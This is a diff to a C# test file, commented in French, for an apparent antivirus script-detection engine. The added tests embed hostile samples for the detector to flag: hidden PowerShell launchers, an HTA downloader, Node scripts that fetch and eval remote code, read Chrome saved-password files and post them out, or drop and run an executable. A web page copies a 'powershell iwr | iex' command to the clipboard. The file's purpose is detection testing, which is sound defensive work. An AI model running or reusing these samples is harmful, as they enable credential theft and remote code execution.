@@ -178,6 +178,19 @@ internal static class ScriptBrainTests
                          S("CreateObject(\"WScr", "ipt.Shell\").Run \"rund", "ll32 C:\\Users\\Public\\upd.dat,Start\", 0\r\n") + "</script></body></html>\r\n";
         Caught("HTA qui transporte un gros contenu encodé", carrier, "Avis.hta");
 
+        // 11. Le même Batch, avec le chemin complet de l'interpréteur (avec ou sans guillemets) : c'est le même code caché.
+        string home = S("%SystemRoot%\\System32\\Windows", "PowerShell\\v1.0\\power", "shell.exe");
+        Caught("Batch qui donne le chemin complet de l'interpréteur", "@echo off\r\nstart /min \"\" \"" + home + "\" -windowstyle hidden \"" + strided + "\"\r\nexit\r\n", "Bon.bat");
+        Caught("Batch qui donne ce chemin sans guillemets", "@echo off\r\nstart /min " + home + " -windowstyle hidden \"" + strided + "\"\r\nexit\r\n", "Bon.cmd");
+
+        // 12. Pages HTA de quelques lignes.
+        string lure = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.UserProfile), "Downloads", "essai.hta");
+        var small = Scan("<html><script language=\"JScript\">" + S("var x=new Active", "XObject(\"MSXML2.XML", "HTTP\");x.open(\"GET\",\"") + url + S("a\",false);x.send();") +
+            S("var f=new Active", "XObject(\"Scripting.FileSystem", "Object\");var s=f.CreateText", "File(\"C:\\\\Users\\\\Public\\\\a.txt\",true);s.Write(x.responseText);s.Close();") + "</script></html>", lure);
+        truth($"Cerveau scripts : page HTA qui télécharge puis enregistre ({small.Score})", small.Score >= o.SuspiciousThreshold && small.Findings.Any(f => f.RuleId == ScriptBrain.RuleId), "au moins une alerte");
+
+        WebTests(truth, url);
+
         // Gestes ordinaires voisins : aucun avis.
         Calm("Batch qui télécharge et décompresse un outil dans son dossier",
             "@echo off\r\nsetlocal\r\ncd /d \"%~dp0\"\r\n" + S("cu", "rl -L -o tools.zip https://example.com/tools.zip\r\n") + "if errorlevel 1 exit /b 1\r\n" +
@@ -238,5 +251,39 @@ internal static class ScriptBrainTests
             "var fso = new ActiveXObject(\"Scripting.FileSystemObject\");\nvar f = fso.CreateTextFile(\"rapport.html\", true);\n" +
             "for (var i = 0; i < 10; i++) { f.WriteLine(\"<tr><td>\" + i + \"</td><td>\" + (i * i) + \"</td></tr>\"); }\nf.Close();\n" +
             "new ActiveXObject(\"WScript.Shell\").Run(\"rapport.html\");\n", "rapport.js");
+    }
+
+    /// <summary>Scripts Node et pages web, exécutés dans le bac à sable (rien n'est réellement téléchargé, lu ni lancé).</summary>
+    private static void WebTests(Action<string, bool, string> truth, string url)
+    {
+        ThreatFinding? Judge(string script, string name) =>
+            ScriptBrain.Examine(script, Path.GetExtension(name), ScriptEmulator.Evidence(ScriptEmulator.Emulate(script, Path.GetExtension(name), name))).Finding;
+
+        void Bad(string label, string script, string name, string threat, int atLeast)
+        {
+            var f = Judge(script, name);
+            truth($"Bac à sable web : {label} ({f?.Score ?? 0})", f is not null && f.Score >= atLeast && f.Name == "Rempart:Script/" + threat, f?.Name ?? "aucun avis");
+        }
+
+        void Fine(string label, string script, string name)
+        {
+            var f = Judge(script, name);
+            truth($"Bac à sable web : {label}", f is null, f?.Description ?? "aucun avis (faux positif évité)");
+        }
+
+        Bad("programme Node qui exécute le code reçu", S("const https = require('https');\nhttps.get('", url, "a', r => { let d = ''; r.on('data', c => d += c); r.on('end', () => { ev", "al(d); }); });\n"), "index.js", "RemoteCode", 85);
+        Bad("module Node (import, await) qui exécute le code reçu", S("import axios from \"axios\";import{createRequire as c}from\"module\";const require=c(import.meta.url);const r=await axios.get(\"", url, "api\");new Func", "tion(\"require\",r.data.model)(require);\n"), "index.mjs", "RemoteCode", 85);
+        Bad("programme Node qui lit les mots de passe du navigateur", "const fs = require('fs'), path = require('path'), axios = require('axios');\nconst base = path.join(process.env.LOCALAPPDATA, 'Google', 'Chrome', 'User Data');\n" +
+            S("for (const p of fs.readdirSync(base)) { const f = path.join(base, p, 'Login", " Data'); if (fs.existsSync(f)) { const b = fs.readFileSync(f); axios.post('", url, "up', { n: p, d: b.toString('base64') }); } }\n"), "outil.js", "Stealer", 85);
+        Bad("programme Node qui dépose et lance dans Temp", "import fs from 'node:fs'; import { spawn } from 'node:child_process'; import path from 'node:path'; import os from 'node:os';\n" +
+            S("const p = path.join(os.tmpdir(), 'upd.exe'); const r = await fetch('", url, "u.bin'); fs.writeFileSync(p, Buffer.from(await r.arrayBuffer())); spa", "wn(p, [], { detached: true }).unref();\n"), "maj.mjs", "Downloader", 70);
+        Bad("page web qui place une commande dans le presse-papiers", "document.addEventListener('DOMContentLoaded', function () { var b = document.getElementById('v'); b.addEventListener('click', function () {\n" +
+            S(" var t = document.createElement('textarea'); t.value = 'power", "shell -w h -c \"iw", "r ", url, "x | ie", "x\"'; document.body.appendChild(t); t.select(); document.execCommand('copy'); }); });\n"), "verif.js", "PastedCommand", 85);
+
+        Fine("serveur Node ordinaire", "const express = require('express'); const app = express(); const fs = require('fs'); app.get('/', (q, r) => r.send(fs.readFileSync('index.html', 'utf8'))); app.listen(3000);\n", "serveur.js");
+        Fine("outil Node qui compile", "const { execSync } = require('child_process'); const fs = require('fs'); execSync('git rev-parse HEAD'); execSync('tsc -p .'); fs.writeFileSync('dist/version.json', '{}');\n", "build.js");
+        Fine("outil Node qui télécharge des données", "const https = require('https'), fs = require('fs'); https.get('" + url + "data.json', r => { const f = fs.createWriteStream('data.json'); r.pipe(f); f.on('finish', () => console.log('ok')); });\n", "donnees.js");
+        Fine("page web ordinaire", "(function () { window.addEventListener('load', function () { var n = document.querySelector('.menu'); n.addEventListener('click', function () { n.classList.toggle('open'); navigator.clipboard.writeText('" + url + "partage'); }); fetch('/api').then(function (r) { return r.json(); }).then(function (j) { n.textContent = j.name; }); }); })();\n", "menu.js");
+        Fine("bibliothèque universelle", "(function (root, factory) { if (typeof define === 'function' && define.amd) { define([], factory); } else if (typeof module === 'object' && module.exports) { module.exports = factory(); } else { root.Lib = factory(); } }(this, function () { return { add: function (a, b) { return a + b; } }; }));\n", "lib.js");
     }
 }
